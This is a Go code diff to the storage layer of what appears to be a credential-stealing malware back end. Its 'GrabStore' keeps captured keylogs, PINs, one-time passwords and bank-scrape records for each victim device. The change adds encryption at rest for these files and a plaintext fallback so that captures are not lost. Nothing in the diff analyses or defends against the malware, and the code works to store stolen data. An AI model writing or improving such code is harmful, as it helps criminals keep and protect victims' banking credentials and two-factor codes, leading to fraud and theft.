@@ -35,7 +35,7 @@ type grabJob struct {
 	fn func()
 }
 
-func NewGrabStore() *GrabStore { return &GrabStore{write: writeGrabJSON} }
+func NewGrabStore() *GrabStore { return &GrabStore{} }
 
 // DeleteDevice removes all persisted data for the given uid.
 func (g *GrabStore) DeleteDevice(uid string) {
@@ -78,13 +78,15 @@ func (g *GrabStore) drain(q *grabQueue) {
 	}
 }
 
-func (g *GrabStore) writeJSON(path string, v any) {
+func (g *GrabStore) writeJSON(path, aad string, v any) {
 	if g.write != nil {
 		g.write(path, v)
 		return
 	}
-	writeGrabJSON(path, v)
+	writeGrabJSONEnc(path, aad, v)
 }
+
+func grabAAD(uid, kind string) string { return kind + ":" + uid }
 
 func grabFilePath(uid, kind string) string {
 	return filepath.Join("data", kind+"_"+uid+".json")
@@ -102,18 +104,54 @@ func writeGrabJSON(path string, v any) {
 	}
 }
 
+// writeGrabJSONEnc encrypts card/key data at rest with the installation key.
+// It falls back to plaintext when the key is unavailable so captures are not
+// lost; the loader accepts both envelopes and the legacy plaintext array.
+func writeGrabJSONEnc(path, aad string, v any) {
+	plain, err := json.Marshal(v)
+	if err != nil {
+		return
+	}
+	data := plain
+	if key, kerr := loadSmsKey(); kerr == nil {
+		if env, eerr := encryptSms(key, aad, plain); eerr == nil {
+			data = env
+		}
+	}
+	tmp := path + ".tmp"
+	if os.WriteFile(tmp, data, 0600) == nil {
+		_ = os.Chmod(path, 0600)
+		_ = os.Rename(tmp, path)
+	}
+}
+
+func readGrabJSON(path, aad string, v any) bool {
+	data, err := os.ReadFile(path)
+	if err != nil {
+		return false
+	}
+	if len(data) > 0 && data[0] == '{' {
+		key, kerr := loadSmsKey()
+		if kerr != nil {
+			return false
+		}
+		plain, derr := decryptSms(key, aad, data)
+		if derr != nil {
+			return false
+		}
+		data = plain
+	}
+	return json.Unmarshal(data, v) == nil
+}
+
 // Keylog ----------------------------------------------------------------
 
 func (g *GrabStore) LoadKeylog(uid string) []KeylogRecord {
 	q := g.queue(uid, "keylog")
 	q.mu.Lock()
 	defer q.mu.Unlock()
-	data, err := os.ReadFile(grabFilePath(uid, "keylog"))
-	if err != nil {
-		return nil
-	}
 	var out []KeylogRecord
-	_ = json.Unmarshal(data, &out)
+	readGrabJSON(grabFilePath(uid, "keylog"), grabAAD(uid, "keylog"), &out)
 	return out
 }
 
@@ -124,7 +162,7 @@ func (g *GrabStore) SaveKeylog(uid string, recs []KeylogRecord) {
 		if len(cp) > maxKeylogPersist {
 			cp = cp[:maxKeylogPersist]
 		}
-		g.writeJSON(grabFilePath(uid, "keylog"), cp)
+		g.writeJSON(grabFilePath(uid, "keylog"), grabAAD(uid, "keylog"), cp)
 	})
 }
 
@@ -134,12 +172,8 @@ func (g *GrabStore) LoadPins(uid string) []PinRecord {
 	q := g.queue(uid, "pins")
 	q.mu.Lock()
 	defer q.mu.Unlock()
-	data, err := os.ReadFile(grabFilePath(uid, "pins"))
-	if err != nil {
-		return nil
-	}
 	var out []PinRecord
-	_ = json.Unmarshal(data, &out)
+	readGrabJSON(grabFilePath(uid, "pins"), grabAAD(uid, "pins"), &out)
 	return out
 }
 
@@ -150,7 +184,7 @@ func (g *GrabStore) SavePins(uid string, recs []PinRecord) {
 		if len(cp) > maxPinsPersist {
 			cp = cp[:maxPinsPersist]
 		}
-		g.writeJSON(grabFilePath(uid, "pins"), cp)
+		g.writeJSON(grabFilePath(uid, "pins"), grabAAD(uid, "pins"), cp)
 	})
 }
 
@@ -160,12 +194,8 @@ func (g *GrabStore) LoadOtps(uid string) []OtpRecord {
 	q := g.queue(uid, "otps")
 	q.mu.Lock()
 	defer q.mu.Unlock()
-	data, err := os.ReadFile(grabFilePath(uid, "otps"))
-	if err != nil {
-		return nil
-	}
 	var out []OtpRecord
-	_ = json.Unmarshal(data, &out)
+	readGrabJSON(grabFilePath(uid, "otps"), grabAAD(uid, "otps"), &out)
 	return out
 }
 
@@ -176,7 +206,7 @@ func (g *GrabStore) SaveOtps(uid string, recs []OtpRecord) {
 		if len(cp) > maxOtpsPersist {
 			cp = cp[:maxOtpsPersist]
 		}
-		g.writeJSON(grabFilePath(uid, "otps"), cp)
+		g.writeJSON(grabFilePath(uid, "otps"), grabAAD(uid, "otps"), cp)
 	})
 }
 
@@ -186,12 +216,8 @@ func (g *GrabStore) LoadBankScrapes(uid string) []BankScrapeRecord {
 	q := g.queue(uid, "banksc")
 	q.mu.Lock()
 	defer q.mu.Unlock()
-	data, err := os.ReadFile(grabFilePath(uid, "banksc"))
-	if err != nil {
-		return nil
-	}
 	var out []BankScrapeRecord
-	_ = json.Unmarshal(data, &out)
+	readGrabJSON(grabFilePath(uid, "banksc"), grabAAD(uid, "banksc"), &out)
 	return out
 }
 
@@ -214,6 +240,6 @@ func (g *GrabStore) SaveBankScrapes(uid string, recs []BankScrapeRecord) {
 		if len(cp) > maxBankScrapePersist {
 			cp = cp[:maxBankScrapePersist]
 		}
-		g.writeJSON(grabFilePath(uid, "banksc"), cp)
+		g.writeJSON(grabFilePath(uid, "banksc"), grabAAD(uid, "banksc"), cp)
 	})
 }
